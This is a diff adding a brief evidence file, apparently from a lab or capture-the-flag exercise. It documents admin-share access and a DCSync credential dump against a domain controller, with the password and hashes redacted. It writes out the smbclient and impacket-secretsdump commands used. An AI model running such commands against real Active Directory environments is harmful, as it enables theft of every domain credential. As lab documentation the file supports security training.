@@ -1,0 +1,16 @@
+[Sanitized Evidence] Privileged Access and DCSync / SecretsDump
+
+Administrative SMB validation:
+smbclient '\\10.49.161.11\C$' -U SANFORD_DAUGHERTY
+
+Directory credential extraction:
+impacket-secretsdump thm.local/SANFORD_DAUGHERTY:'[REDACTED]'@10.49.161.11 -just-dc
+
+Result:
+The account possessed sufficient privilege to access the administrative C$ share and
+extract Active Directory credential material via directory replication techniques.
+
+Sensitive material removed:
+- Plaintext password
+- NTDS / NTLM password hashes
+- Reusable authentication material
